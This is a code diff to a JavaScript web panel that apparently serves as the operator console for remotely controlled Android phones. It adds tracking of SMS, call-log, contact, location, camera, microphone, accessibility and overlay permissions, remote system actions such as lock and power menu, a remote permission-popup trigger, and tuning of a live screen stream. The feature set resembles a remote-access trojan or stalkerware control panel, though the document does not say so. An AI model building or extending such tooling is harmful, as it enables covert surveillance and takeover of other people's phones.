@@ -18,6 +18,19 @@ function formatNowLabel() {
 
 const MAX_COMMAND_QUEUE = 5;
 
+const GLOBAL_ACTION_COMMANDS = [
+  { cmd: 'HOME', label: 'Home Screen', shortLabel: 'Home' },
+  { cmd: 'BACK', label: 'Back', shortLabel: 'Back' },
+  { cmd: 'RECENTS', label: 'Recent Apps', shortLabel: 'Recents' },
+  { cmd: 'NOTIFICATIONS', label: 'Notification Panel', shortLabel: 'Notifs' },
+  { cmd: 'QUICK_SETTINGS', label: 'Quick Settings', shortLabel: 'Quick Set' },
+  { cmd: 'LOCK_SCREEN', label: 'Phone Lock', shortLabel: 'Lock' },
+  { cmd: 'POWER_DIALOG', label: 'Power Menu', shortLabel: 'Power' },
+  { cmd: 'SCREENSHOT', label: 'Screenshot', shortLabel: 'Shot' },
+  { cmd: 'SPLIT_SCREEN', label: 'Split Screen', shortLabel: 'Split' },
+  { cmd: 'ACCESSIBILITY_BUTTON', label: 'Accessibility Button', shortLabel: 'Access' },
+];
+
 // --- Application State ---
 const state = {
   loadingDevices: true,
@@ -34,9 +47,13 @@ const state = {
   commands: [],
   screenData: null,
   screenControl: null,
+  permissions: null,
   screenControlMode: 'tap', // tap | swipe
   screenSizeMode: 'normal', // mini | normal | max
   castStep: 'idle', // idle | allowed | started | stopped
+  screenFrameDelayMs: 350,
+  screenImageQuality: 60,
+  screenFrameConfigDirty: false,
   lastTapMarker: null,
   swipeTrail: null,
   markerClearTimer: null,
@@ -44,20 +61,15 @@ const state = {
   frameSwapTimer: null,
   lastCommittedFrameSrc: '',
   latestPendingFrameSrc: '',
-  screen: 'home', // lock | home | phone | messages | contacts | apps | commands | screen | settings
+  screen: 'home', // home | phone | messages | contacts | apps | commands | screen | settings
   screenHistory: [],
-  locked: false,
   shadeOpen: false,
-  phoneTab: 'all', // all | missed | dialer
-  dialNumber: '',
+  phoneTab: 'all', // all | missed
   activeThreadPhone: null,
-  showNewMessageForm: false,
   contactSearch: '',
-  showAddContactForm: false,
   expandedContactId: null,
   appSearch: '',
   appCategory: 'All',
-  showInstallAppForm: false,
   inspectorTab: 'status',
   rootUnsub: null,
   deviceUnsub: null,
@@ -77,6 +89,18 @@ function esc(value) {
 
 function cleanText(value, maxLen) {
   return String(value ?? '').trim().slice(0, maxLen);
+}
+
+function clampFrameDelayMs(value) {
+  const num = Number(value);
+  if (!Number.isFinite(num)) return 350;
+  return Math.max(50, Math.min(5000, Math.round(num)));
+}
+
+function clampImageQuality(value) {
+  const num = Number(value);
+  if (!Number.isFinite(num)) return 60;
+  return Math.max(10, Math.min(100, Math.round(num)));
 }
 
 function formatDuration(sec) {
@@ -339,6 +363,264 @@ function normalizeScreenControlNode(uidNode) {
   return raw;
 }
 
+function parsePermissionState(rawVal) {
+  if (rawVal === undefined || rawVal === null || rawVal === '') {
+    return { state: 'unknown', detail: '' };
+  }
+  if (typeof rawVal === 'boolean') {
+    return { state: rawVal ? 'granted' : 'denied', detail: '' };
+  }
+  if (typeof rawVal === 'number') {
+    if (rawVal === 1) return { state: 'granted', detail: '' };
+    if (rawVal === 0) return { state: 'denied', detail: '' };
+    return { state: 'unknown', detail: '' };
+  }
+  if (typeof rawVal === 'string') {
+    const v = rawVal.trim().toLowerCase();
+    if (['true', '1', 'granted', 'allow', 'allowed', 'enabled', 'enable', 'on', 'yes', 'ok', 'active'].includes(v)) {
+      return { state: 'granted', detail: '' };
+    }
+    if (['false', '0', 'denied', 'deny', 'disabled', 'disable', 'off', 'no', 'revoked', 'blocked'].includes(v)) {
+      return { state: 'denied', detail: '' };
+    }
+    return { state: 'unknown', detail: rawVal.trim().slice(0, 40) };
+  }
+  if (typeof rawVal === 'object') {
+    const candidate =
+      rawVal.granted ??
+      rawVal.allowed ??
+      rawVal.enabled ??
+      rawVal.active ??
+      rawVal.isGranted ??
+      rawVal.isEnabled ??
+      rawVal.status ??
+      rawVal.state;
+    const parsed = parsePermissionState(candidate);
+    const detail = cleanText(rawVal.note || rawVal.label || rawVal.reason || '', 48);
+    return { state: parsed.state, detail };
+  }
+  return { state: 'unknown', detail: '' };
+}
+
+function pickPermissionValue(sources, keys) {
+  for (const src of sources) {
+    if (!src || typeof src !== 'object') continue;
+    for (const key of keys) {
+      if (src[key] !== undefined && src[key] !== null) {
+        return src[key];
+      }
+      const lowerKey = key.toLowerCase();
+      for (const actualKey of Object.keys(src)) {
+        if (actualKey.toLowerCase() === lowerKey && src[actualKey] !== undefined && src[actualKey] !== null) {
+          return src[actualKey];
+        }
+      }
+    }
+  }
+  return undefined;
+}
+
+function formatPermissionTitle(key) {
+  return String(key)
+    .replace(/^android\.permission\./i, '')
+    .replace(/[_-]+/g, ' ')
+    .replace(/([a-z])([A-Z])/g, '$1 $2')
+    .replace(/\s+/g, ' ')
+    .trim()
+    .replace(/\b\w/g, (c) => c.toUpperCase());
+}
+
+function normalizePermissionsNode(uidNode) {
+  if (!uidNode || typeof uidNode !== 'object') return null;
+  const rawPerms =
+    (uidNode.permissions && typeof uidNode.permissions === 'object' ? uidNode.permissions : null) ||
+    (uidNode.permission && typeof uidNode.permission === 'object' ? uidNode.permission : null) ||
+    (uidNode.perms && typeof uidNode.perms === 'object' ? uidNode.perms : null) ||
+    (uidNode.status?.permissions && typeof uidNode.status.permissions === 'object' ? uidNode.status.permissions : null);
+
+  const statusObj = uidNode.status && typeof uidNode.status === 'object' ? uidNode.status : {};
+  const screenObj = uidNode.screen && typeof uidNode.screen === 'object' ? uidNode.screen : {};
+  const sources = [rawPerms, statusObj, screenObj, uidNode];
+
+  const defs = [
+    {
+      key: 'screenCapture',
+      label: 'Screen Cast',
+      shortLabel: 'Cast',
+      aliases: [
+        'screenCapture',
+        'screen_capture',
+        'screenCast',
+        'screen_cast',
+        'mediaProjection',
+        'media_projection',
+        'screenPermission',
+        'screen_permission',
+        'permissionGranted',
+        'castPermission',
+      ],
+    },
+    {
+      key: 'accessibility',
+      label: 'Accessibility',
+      shortLabel: 'Access',
+      aliases: [
+        'accessibility',
+        'accessibilityService',
+        'accessibility_service',
+        'accessibilityEnabled',
+        'accessibility_enabled',
+        'accessibilityPermission',
+      ],
+    },
+    {
+      key: 'overlay',
+      label: 'Display Over Apps',
+      shortLabel: 'Overlay',
+      aliases: [
+        'overlay',
+        'systemAlertWindow',
+        'SYSTEM_ALERT_WINDOW',
+        'overlayPermission',
+        'overlay_permission',
+        'drawOverApps',
+      ],
+    },
+    {
+      key: 'sms',
+      label: 'SMS Access',
+      shortLabel: 'SMS',
+      aliases: ['sms', 'readSms', 'READ_SMS', 'receiveSms', 'RECEIVE_SMS', 'smsPermission', 'sms_permission'],
+    },
+    {
+      key: 'callLog',
+      label: 'Call Log',
+      shortLabel: 'Calls',
+      aliases: ['callLog', 'call_log', 'readCallLog', 'READ_CALL_LOG', 'callLogPermission'],
+    },
+    {
+      key: 'contacts',
+      label: 'Contacts',
+      shortLabel: 'Contacts',
+      aliases: ['contacts', 'readContacts', 'READ_CONTACTS', 'contactsPermission'],
+    },
+    {
+      key: 'phoneState',
+      label: 'Phone State',
+      shortLabel: 'Phone',
+      aliases: ['phoneState', 'readPhoneState', 'READ_PHONE_STATE', 'phonePermission', 'callPhone', 'CALL_PHONE'],
+    },
+    {
+      key: 'location',
+      label: 'Location',
+      shortLabel: 'GPS',
+      aliases: ['location', 'fineLocation', 'ACCESS_FINE_LOCATION', 'coarseLocation', 'locationPermission'],
+    },
+    {
+      key: 'notifications',
+      label: 'Notifications',
+      shortLabel: 'Notifs',
+      aliases: [
+        'notifications',
+        'notificationListener',
+        'notification_listener',
+        'postNotifications',
+        'POST_NOTIFICATIONS',
+        'notificationPermission',
+      ],
+    },
+    {
+      key: 'camera',
+      label: 'Camera',
+      shortLabel: 'Cam',
+      aliases: ['camera', 'CAMERA', 'cameraPermission'],
+    },
+    {
+      key: 'microphone',
+      label: 'Microphone',
+      shortLabel: 'Mic',
+      aliases: ['microphone', 'recordAudio', 'RECORD_AUDIO', 'micPermission'],
+    },
+    {
+      key: 'storage',
+      label: 'Storage / Files',
+      shortLabel: 'Files',
+      aliases: ['storage', 'manageExternalStorage', 'MANAGE_EXTERNAL_STORAGE', 'readExternalStorage', 'storagePermission'],
+    },
+    {
+      key: 'batteryOptimization',
+      label: 'Battery Unrestricted',
+      shortLabel: 'Battery',
+      aliases: [
+        'batteryOptimization',
+        'ignoreBatteryOptimization',
+        'ignoreBatteryOptimizations',
+        'batteryUnrestricted',
+        'REQUEST_IGNORE_BATTERY_OPTIMIZATIONS',
+      ],
+    },
+  ];
+
+  const matchedAliasSet = new Set();
+  const items = [];
+  let hasSource = Boolean(rawPerms);
+
+  for (const def of defs) {
+    def.aliases.forEach((a) => matchedAliasSet.add(a.toLowerCase()));
+    const rawVal = pickPermissionValue(sources, def.aliases);
+    if (rawVal !== undefined) hasSource = true;
+    const parsed = parsePermissionState(rawVal);
+    items.push({
+      key: def.key,
+      label: def.label,
+      shortLabel: def.shortLabel,
+      state: parsed.state,
+      granted: parsed.state === 'granted',
+      detail: parsed.detail,
+    });
+  }
+
+  if (rawPerms) {
+    const metaSkip = new Set(['updatedat', 'lastupdated', 'timestamp', 'ts', 'status', 'note', 'uid', 'deviceuid']);
+    for (const [k, v] of Object.entries(rawPerms)) {
+      const lower = k.toLowerCase();
+      if (metaSkip.has(lower) || matchedAliasSet.has(lower)) continue;
+      if (v === null || v === undefined) continue;
+      const parsed = parsePermissionState(v);
+      const label = formatPermissionTitle(k);
+      items.push({
+        key: k,
+        label,
+        shortLabel: label.slice(0, 10),
+        state: parsed.state,
+        granted: parsed.state === 'granted',
+        detail: parsed.detail,
+      });
+    }
+  }
+
+  const grantedCount = items.filter((item) => item.state === 'granted').length;
+  const deniedCount = items.filter((item) => item.state === 'denied').length;
+  const unknownCount = items.filter((item) => item.state === 'unknown').length;
+  const knownCount = grantedCount + deniedCount;
+  const findState = (k) => items.find((i) => i.key === k)?.state || 'unknown';
+
+  return {
+    hasSource,
+    items,
+    grantedCount,
+    deniedCount,
+    unknownCount,
+    knownCount,
+    totalCount: items.length,
+    screenCapture: findState('screenCapture'),
+    accessibility: findState('accessibility'),
+    overlay: findState('overlay'),
+    updatedAt: rawPerms?.updatedAt || rawPerms?.timestamp || statusObj?.updatedAt || null,
+    raw: rawPerms || null,
+  };
+}
+
 function resolveCollectionKey(uidNode, candidates, fallback) {
   if (uidNode && typeof uidNode === 'object') {
     for (const k of candidates) {
@@ -354,9 +636,6 @@ function updateClocks() {
   const shortTime = now.toLocaleTimeString([], { hour: '2-digit', minute: '2-digit', hour12: false });
   const clockEl = document.getElementById('sb-clock');
   if (clockEl) clockEl.textContent = shortTime;
-
-  const lockClock = document.getElementById('lock-clock-display');
-  if (lockClock) lockClock.textContent = shortTime;
 }
 setInterval(updateClocks, 15000);
 
@@ -395,6 +674,10 @@ function returnToUidList() {
   state.commands = [];
   state.screenData = null;
   state.screenControl = null;
+  state.permissions = null;
+  state.screenFrameDelayMs = 350;
+  state.screenImageQuality = 60;
+  state.screenFrameConfigDirty = false;
   state.lastTapMarker = null;
   state.swipeTrail = null;
   if (state.frameSwapTimer) {
@@ -405,7 +688,6 @@ function returnToUidList() {
   state.lastCommittedFrameSrc = '';
   state.latestPendingFrameSrc = '';
   state.shadeOpen = false;
-  state.locked = false;
   state.screen = 'home';
   document.getElementById('rtdb-inspector-modal')?.classList.add('hidden');
   renderAll();
@@ -481,8 +763,12 @@ function selectDeviceUid(deviceUid) {
   state.commands = [];
   state.screenData = null;
   state.screenControl = null;
+  state.permissions = null;
   state.screenSizeMode = 'normal';
   state.castStep = 'idle';
+  state.screenFrameDelayMs = 350;
+  state.screenImageQuality = 60;
+  state.screenFrameConfigDirty = false;
   state.lastTapMarker = null;
   state.swipeTrail = null;
   if (state.frameSwapTimer) {
@@ -494,7 +780,6 @@ function selectDeviceUid(deviceUid) {
   state.latestPendingFrameSrc = '';
   state.activeThreadPhone = null;
   state.expandedContactId = null;
-  state.locked = false;
   state.screen = 'home';
   state.screenHistory = [];
   renderAll();
@@ -515,6 +800,25 @@ function selectDeviceUid(deviceUid) {
         state.commands = normalizeCommands(node);
         state.screenData = normalizeScreenNode(node);
         state.screenControl = normalizeScreenControlNode(node);
+        state.permissions = normalizePermissionsNode(node);
+        if (!state.screenFrameConfigDirty) {
+          const rawDelay =
+            node?.screen?.frameDelayMs ??
+            node?.screen?.delayMs ??
+            node?.screenControl?.frameDelayMs ??
+            node?.screenControl?.delayMs;
+          const rawQuality =
+            node?.screen?.imageQuality ??
+            node?.screen?.quality ??
+            node?.screenControl?.imageQuality ??
+            node?.screenControl?.quality;
+          if (rawDelay !== undefined && rawDelay !== null && rawDelay !== '' && Number.isFinite(Number(rawDelay))) {
+            state.screenFrameDelayMs = clampFrameDelayMs(rawDelay);
+          }
+          if (rawQuality !== undefined && rawQuality !== null && rawQuality !== '' && Number.isFinite(Number(rawQuality))) {
+            state.screenImageQuality = clampImageQuality(rawQuality);
+          }
+        }
         void trimExcessCommandsOnServer(deviceUid, node);
       } else {
         state.status = null;
@@ -525,6 +829,7 @@ function selectDeviceUid(deviceUid) {
         state.commands = [];
         state.screenData = null;
         state.screenControl = null;
+        state.permissions = null;
       }
       renderAll();
     },
@@ -535,106 +840,7 @@ function selectDeviceUid(deviceUid) {
   );
 }
 
-// --- RTDB Mutation Helpers ---
-async function updateDeviceStatusFields(fields) {
-  if (!state.activeUid || !state.status) return;
-  const rtdb = getRtdb();
-  const path = devicePath(state.activeUid, 'status');
-  const rawStatus = state.rawUidNode?.status || {};
-  const mappedFields = { ...fields };
-  if ('batteryLevel' in mappedFields && rawStatus.battery !== undefined && rawStatus.batteryLevel === undefined) {
-    mappedFields.battery = mappedFields.batteryLevel;
-    delete mappedFields.batteryLevel;
-  }
-  if ('isCharging' in mappedFields && rawStatus.charging !== undefined && rawStatus.isCharging === undefined) {
-    mappedFields.charging = mappedFields.isCharging;
-    delete mappedFields.isCharging;
-  }
-  try {
-    const patch = {
-      ...mappedFields,
-      updatedAt: Date.now(),
-    };
-    if (rawStatus.lastSeen !== undefined && !('lastSeen' in patch)) {
-      patch.lastSeen = Date.now();
-    }
-    await update(ref(rtdb, path), patch);
-  } catch (err) {
-    handleRtdbError(err, OperationType.UPDATE, path);
-    showErrorBanner(err.message);
-  }
-}
-
-async function saveDeviceName(newName) {
-  const safeName = cleanText(newName, 64);
-  if (!safeName || !state.activeUid) return;
-  await updateDeviceStatusFields({ deviceName: safeName });
-  showPhoneToast('Device Renamed', safeName);
-}
-
-async function logCallEntry({ name, phoneNumber, type, durationSec }) {
-  if (!state.activeUid) return;
-  const safeNumber = cleanText(phoneNumber, 32);
-  if (!safeNumber) return;
-  const matchedContact = state.contacts.find((c) => c.phoneNumber === safeNumber);
-  const safeName = cleanText(name || matchedContact?.name || safeNumber, 80);
-  const safeType = ['incoming', 'outgoing', 'missed'].includes(type) ? type : 'outgoing';
-  const safeDuration = Math.max(0, Math.min(86400, Math.round(Number(durationSec) || 0)));
-  const callKey = resolveCollectionKey(state.rawUidNode, ['calllog', 'callLog', 'calls'], 'calllog');
-  const path = devicePath(state.activeUid, callKey);
-  try {
-    await push(ref(getRtdb(), path), {
-      name: safeName,
-      phoneNumber: safeNumber,
-      type: safeType,
-      durationSec: safeDuration,
-      timestampLabel: `Today, ${formatNowLabel()}`,
-      createdAt: Date.now(),
-    });
-  } catch (err) {
-    handleRtdbError(err, OperationType.CREATE, path);
-    showErrorBanner(err.message);
-  }
-}
-
-async function deleteCallEntry(callId) {
-  if (!state.activeUid || !callId) return;
-  const callKey = resolveCollectionKey(state.rawUidNode, ['calllog', 'callLog', 'calls'], 'calllog');
-  const path = devicePath(state.activeUid, `${callKey}/${callId}`);
-  try {
-    await remove(ref(getRtdb(), path));
-  } catch (err) {
-    handleRtdbError(err, OperationType.DELETE, path);
-    showErrorBanner(err.message);
-  }
-}
-
-async function sendSmsMessage({ senderName, phoneNumber, body, direction = 'outbound' }) {
-  if (!state.activeUid) return;
-  const safeNumber = cleanText(phoneNumber, 32);
-  const safeBody = cleanText(body, 1000);
-  if (!safeNumber || !safeBody) return;
-  const matchedContact = state.contacts.find((c) => c.phoneNumber === safeNumber);
-  const safeName = cleanText(senderName || matchedContact?.name || safeNumber, 80);
-  const safeDir = direction === 'inbound' ? 'inbound' : 'outbound';
-  const msgKey = resolveCollectionKey(state.rawUidNode, ['messages', 'msg', 'MSG', 'sms'], 'messages');
-  const path = devicePath(state.activeUid, msgKey);
-  try {
-    await push(ref(getRtdb(), path), {
-      senderName: safeName,
-      phoneNumber: safeNumber,
-      body: safeBody,
-      direction: safeDir,
-      unread: safeDir === 'inbound',
-      timestampLabel: formatNowLabel(),
-      createdAt: Date.now(),
-    });
-  } catch (err) {
-    handleRtdbError(err, OperationType.CREATE, path);
-    showErrorBanner(err.message);
-  }
-}
-
+// --- RTDB Helpers ---
 async function markThreadRead(phoneNumber) {
   if (!state.activeUid || !phoneNumber) return;
   const msgKey = resolveCollectionKey(state.rawUidNode, ['messages', 'msg', 'MSG', 'sms'], 'messages');
@@ -647,104 +853,6 @@ async function markThreadRead(phoneNumber) {
     } catch (err) {
       handleRtdbError(err, OperationType.UPDATE, msgPath);
     }
-  }
-}
-
-async function addContactEntry({ name, phoneNumber, email, company }) {
-  if (!state.activeUid) return;
-  const safeName = cleanText(name, 80);
-  const safePhone = cleanText(phoneNumber, 32);
-  if (!safeName || !safePhone) return;
-  const contactKey = resolveCollectionKey(state.rawUidNode, ['contacts', 'contact'], 'contacts');
-  const path = devicePath(state.activeUid, contactKey);
-  try {
-    await push(ref(getRtdb(), path), {
-      name: safeName,
-      phoneNumber: safePhone,
-      email: cleanText(email, 120),
-      company: cleanText(company, 80),
-      favorite: false,
-    });
-    showPhoneToast('Contact Saved', safeName);
-  } catch (err) {
-    handleRtdbError(err, OperationType.CREATE, path);
-    showErrorBanner(err.message);
-  }
-}
-
-async function toggleContactFavorite(contact) {
-  if (!state.activeUid || !contact) return;
-  const contactKey = resolveCollectionKey(state.rawUidNode, ['contacts', 'contact'], 'contacts');
-  const path = devicePath(state.activeUid, `${contactKey}/${contact.id}`);
-  try {
-    await update(ref(getRtdb(), path), { favorite: !contact.favorite });
-  } catch (err) {
-    handleRtdbError(err, OperationType.UPDATE, path);
-    showErrorBanner(err.message);
-  }
-}
-
-async function deleteContactEntry(contactId) {
-  if (!state.activeUid || !contactId) return;
-  const contactKey = resolveCollectionKey(state.rawUidNode, ['contacts', 'contact'], 'contacts');
-  const path = devicePath(state.activeUid, `${contactKey}/${contactId}`);
-  try {
-    await remove(ref(getRtdb(), path));
-    if (state.expandedContactId === contactId) state.expandedContactId = null;
-  } catch (err) {
-    handleRtdbError(err, OperationType.DELETE, path);
-    showErrorBanner(err.message);
-  }
-}
-
-async function installAppEntry({ name, packageName, version, sizeMb, category }) {
-  if (!state.activeUid) return;
-  const safeName = cleanText(name, 64);
-  const safePkg = cleanText(packageName, 128);
-  if (!safeName || safePkg.length < 3) return;
-  const validCats = ['System', 'Communication', 'Utilities', 'Media', 'Productivity'];
-  const safeCat = validCats.includes(category) ? category : 'Utilities';
-  const appsKey = resolveCollectionKey(state.rawUidNode, ['apps', 'applist', 'appList'], 'apps');
-  const path = devicePath(state.activeUid, appsKey);
-  try {
-    await push(ref(getRtdb(), path), {
-      name: safeName,
-      packageName: safePkg,
-      version: cleanText(version || '1.0.0', 24),
-      sizeMb: Math.max(1, Math.min(50000, Math.round(Number(sizeMb) || 32))),
-      category: safeCat,
-      systemApp: false,
-      enabled: true,
-    });
-    showPhoneToast('App Installed', `${safeName} (${safeCat})`);
-  } catch (err) {
-    handleRtdbError(err, OperationType.CREATE, path);
-    showErrorBanner(err.message);
-  }
-}
-
-async function toggleAppEnabled(appItem) {
-  if (!state.activeUid || !appItem) return;
-  const appsKey = resolveCollectionKey(state.rawUidNode, ['apps', 'applist', 'appList'], 'apps');
-  const path = devicePath(state.activeUid, `${appsKey}/${appItem.id}`);
-  try {
-    await update(ref(getRtdb(), path), { enabled: !appItem.enabled });
-  } catch (err) {
-    handleRtdbError(err, OperationType.UPDATE, path);
-    showErrorBanner(err.message);
-  }
-}
-
-async function uninstallAppEntry(appItem) {
-  if (!state.activeUid || !appItem || appItem.systemApp) return;
-  const appsKey = resolveCollectionKey(state.rawUidNode, ['apps', 'applist', 'appList'], 'apps');
-  const path = devicePath(state.activeUid, `${appsKey}/${appItem.id}`);
-  try {
-    await remove(ref(getRtdb(), path));
-    showPhoneToast('App Uninstalled', appItem.name);
-  } catch (err) {
-    handleRtdbError(err, OperationType.DELETE, path);
-    showErrorBanner(err.message);
   }
 }
 
@@ -998,34 +1106,111 @@ async function sendScreenTapControl({
   }
 }
 
+async function sendGlobalActionCommand(cmd, label = '') {
+  if (!state.activeUid) return;
+  const safeCmd = cleanText(cmd, 64).toUpperCase().replace(/\s+/g, '_');
+  if (!safeCmd) return;
+
+  const rtdb = getRtdb();
+  const controlKey = resolveCollectionKey(state.rawUidNode, ['screenControl', 'screen_control', 'control'], 'screenControl');
+  const controlPath = devicePath(state.activeUid, controlKey);
+  const cmdKey = resolveCollectionKey(state.rawUidNode, ['commands', 'command', 'cmd'], 'commands');
+  const cmdPath = devicePath(state.activeUid, cmdKey);
+  const now = Date.now();
+
+  const controlPayload = {
+    action: safeCmd,
+    key: safeCmd,
+    status: 'pending',
+    timestamp: now,
+  };
+
+  const readout = document.getElementById('remote-screen-coord-readout');
+  if (readout) {
+    readout.textContent = `CMD: ${safeCmd}`;
+  }
+  showPhoneToast(label ? `${label} Sent` : 'Command Sent', `${safeCmd} → /${cmdPath}`);
+
+  try {
+    await Promise.all([
+      set(ref(rtdb, controlPath), controlPayload),
+      pushCommandCapped(cmdKey, cmdPath, {
+        command: safeCmd,
+        target: 'system',
+        action: safeCmd,
+        key: safeCmd,
+        status: 'pending',
+        payload: JSON.stringify({ action: safeCmd, key: safeCmd }),
+        timestampLabel: formatNowLabel(),
+        createdAt: now,
+      }),
+    ]);
+  } catch (err) {
+    handleRtdbError(err, OperationType.WRITE, cmdPath);
+    showErrorBanner(err.message);
+  }
+}
+
 function getEffectiveCastState() {
   const streaming = Boolean(state.screenData?.streaming);
   const ctrlAction = String(state.screenControl?.action || '').toUpperCase();
+  const permState = state.permissions?.screenCapture || 'unknown';
+  const permDenied = !streaming && permState === 'denied' && state.castStep !== 'allowed';
   const allowed =
+    streaming ||
+    (permState === 'granted' && state.castStep !== 'stopped') ||
     state.castStep === 'allowed' ||
     state.castStep === 'started' ||
-    streaming ||
     ctrlAction === 'ALLOW_PERMISSION' ||
     ctrlAction === 'START_CAST';
   const started = streaming || state.castStep === 'started';
   const stopped = !streaming && state.castStep === 'stopped';
-  return { streaming, allowed, started, stopped };
+  return { streaming, allowed, started, stopped, permDenied };
+}
+
+function permChipClass(permState) {
+  if (permState === 'granted') return 'bg-emerald-500/15 border-emerald-500/40 text-emerald-300';
+  if (permState === 'denied') return 'bg-red-500/15 border-red-500/40 text-red-300';
+  return 'bg-slate-900 border-slate-700 text-slate-400';
+}
+
+function permStatusText(permState) {
+  if (permState === 'granted') return 'OK';
+  if (permState === 'denied') return 'DENIED';
+  return '—';
+}
+
+function buildLiveScreenPermStripHtml() {
+  const perms = state.permissions;
+  const castState = perms?.screenCapture || 'unknown';
+  const accState = perms?.accessibility || 'unknown';
+  const ovlState = perms?.overlay || 'unknown';
+  const summary = perms ? `${perms.grantedCount}/${perms.totalCount}` : '0/0';
+  return `
+    <span class="px-1.5 py-0.5 rounded border ${permChipClass(castState)}">Cast:${permStatusText(castState)}</span>
+    <span class="px-1.5 py-0.5 rounded border ${permChipClass(accState)}">Access:${permStatusText(accState)}</span>
+    <span class="px-1.5 py-0.5 rounded border ${permChipClass(ovlState)}">Overlay:${permStatusText(ovlState)}</span>
+    <button type="button" data-nav="settings" class="ml-auto text-cyan-300 hover:text-cyan-200 underline decoration-dotted cursor-pointer shrink-0">Perms ${esc(summary)}</button>
+  `;
 }
 
 function updateCastFlowButtonsDom() {
-  const { streaming, allowed, started, stopped } = getEffectiveCastState();
+  const { streaming, allowed, started, stopped, permDenied } = getEffectiveCastState();
   const allowBtn = document.getElementById('btn-cast-allow');
   const startBtn = document.getElementById('btn-cast-start');
   const stopBtn = document.getElementById('btn-cast-stop');
   const badge = document.getElementById('remote-screen-live-badge');
+  const permStrip = document.getElementById('remote-screen-perm-strip');
 
   if (allowBtn) {
     allowBtn.className = `py-1.5 px-2 text-[10px] sm:text-[11px] font-mono-tabular font-semibold border rounded-lg cursor-pointer transition-colors ${
       allowed
         ? 'bg-cyan-500/20 border-cyan-400/60 text-cyan-200'
-        : 'bg-[#07130e] border-cyan-500/35 text-cyan-300 hover:bg-cyan-500/15'
+        : permDenied
+          ? 'bg-red-500/15 border-red-400/50 text-red-200 hover:bg-red-500/25'
+          : 'bg-[#07130e] border-cyan-500/35 text-cyan-300 hover:bg-cyan-500/15'
     }`;
-    allowBtn.textContent = allowed ? '✓ 1. Allow' : '1. Allow';
+    allowBtn.textContent = allowed ? '✓ 1. Allow' : permDenied ? '! 1. Allow' : '1. Allow';
   }
 
   if (startBtn) {
@@ -1047,14 +1232,33 @@ function updateCastFlowButtonsDom() {
   }
 
   if (badge) {
-    badge.textContent = streaming ? 'LIVE' : allowed ? 'ALLOWED' : 'IDLE';
-    badge.className = `px-2 py-0.5 text-[10px] font-mono-tabular font-semibold rounded-md border ${
+    badge.textContent = streaming ? 'LIVE' : permDenied ? 'DENIED' : allowed ? 'ALLOWED' : 'IDLE';
+    badge.className = `px-1.5 py-0.5 text-[9px] sm:text-[10px] font-mono-tabular font-semibold rounded-md border ${
       streaming
         ? 'bg-emerald-500/20 border-emerald-400/50 text-emerald-300'
-        : allowed
-          ? 'bg-cyan-500/15 border-cyan-400/40 text-cyan-300'
-          : 'bg-slate-900 border-slate-700 text-slate-400'
+        : permDenied
+          ? 'bg-red-500/15 border-red-400/50 text-red-300'
+          : allowed
+            ? 'bg-cyan-500/15 border-cyan-400/40 text-cyan-300'
+            : 'bg-slate-900 border-slate-700 text-slate-400'
     }`;
+  }
+
+  if (permStrip) {
+    permStrip.innerHTML = buildLiveScreenPermStripHtml();
+  }
+}
+
+function syncScreenFrameInputsDom() {
+  if (state.screenFrameConfigDirty) return;
+  const delayInput = document.getElementById('input-screen-delay-ms');
+  const qualInput = document.getElementById('input-screen-quality');
+  const activeEl = document.activeElement;
+  if (delayInput && activeEl !== delayInput) {
+    delayInput.value = String(state.screenFrameDelayMs);
+  }
+  if (qualInput && activeEl !== qualInput) {
+    qualInput.value = String(state.screenImageQuality);
   }
 }
 
@@ -1077,9 +1281,23 @@ async function sendCastStepCommand(step) {
   let toastTitle = 'Allow Popup Sent';
 
   if (step === 'start') {
+    const delayInput = document.getElementById('input-screen-delay-ms');
+    const qualInput = document.getElementById('input-screen-quality');
+    const safeDelayMs = clampFrameDelayMs(delayInput?.value ?? state.screenFrameDelayMs);
+    const safeQuality = clampImageQuality(qualInput?.value ?? state.screenImageQuality);
+    state.screenFrameDelayMs = safeDelayMs;
+    state.screenImageQuality = safeQuality;
+    state.screenFrameConfigDirty = false;
+    if (delayInput) delayInput.value = String(safeDelayMs);
+    if (qualInput) qualInput.value = String(safeQuality);
+
     commandName = 'START_SCREEN_STREAM';
     controlPayload = {
       action: 'START_CAST',
+      frameDelayMs: safeDelayMs,
+      delayMs: safeDelayMs,
+      imageQuality: safeQuality,
+      quality: safeQuality,
       status: 'pending',
       timestamp: now,
     };
@@ -1109,6 +1327,58 @@ async function sendCastStepCommand(step) {
         target: 'screen',
         ...controlPayload,
         payload: JSON.stringify(controlPayload),
+        timestampLabel: formatNowLabel(),
+        createdAt: now,
+      }),
+    ]);
+  } catch (err) {
+    handleRtdbError(err, OperationType.WRITE, cmdPath);
+    showErrorBanner(err.message);
+  }
+}
+
+async function sendScreenFrameConfig({ delayMs, quality }) {
+  if (!state.activeUid) return;
+  const safeDelayMs = clampFrameDelayMs(delayMs);
+  const safeQuality = clampImageQuality(quality);
+
+  state.screenFrameDelayMs = safeDelayMs;
+  state.screenImageQuality = safeQuality;
+  state.screenFrameConfigDirty = false;
+  syncScreenFrameInputsDom();
+
+  const rtdb = getRtdb();
+  const controlKey = resolveCollectionKey(state.rawUidNode, ['screenControl', 'screen_control', 'control'], 'screenControl');
+  const controlPath = devicePath(state.activeUid, controlKey);
+  const cmdKey = resolveCollectionKey(state.rawUidNode, ['commands', 'command', 'cmd'], 'commands');
+  const cmdPath = devicePath(state.activeUid, cmdKey);
+  const now = Date.now();
+
+  const controlPayload = {
+    action: 'SET_SCREEN_CONFIG',
+    frameDelayMs: safeDelayMs,
+    delayMs: safeDelayMs,
+    imageQuality: safeQuality,
+    quality: safeQuality,
+    status: 'pending',
+    timestamp: now,
+  };
+
+  showPhoneToast('Frame Config Sent', `${safeDelayMs}ms · ${safeQuality}% quality`);
+
+  try {
+    await Promise.all([
+      set(ref(rtdb, controlPath), controlPayload),
+      pushCommandCapped(cmdKey, cmdPath, {
+        command: 'SET_SCREEN_CONFIG',
+        target: 'screen',
+        ...controlPayload,
+        payload: JSON.stringify({
+          frameDelayMs: safeDelayMs,
+          delayMs: safeDelayMs,
+          imageQuality: safeQuality,
+          quality: safeQuality,
+        }),
         timestampLabel: formatNowLabel(),
         createdAt: now,
       }),
@@ -1164,9 +1434,6 @@ async function sendAppLaunchRequest({ appName = '', packageName = '', appId = ''
 // --- Navigation Inside Phone Emulator ---
 function navigateTo(nextScreen) {
   if (!state.activeUid) return;
-  if (state.locked && nextScreen !== 'lock') {
-    state.locked = false;
-  }
   if (state.screen !== nextScreen) {
     state.screenHistory.push(state.screen);
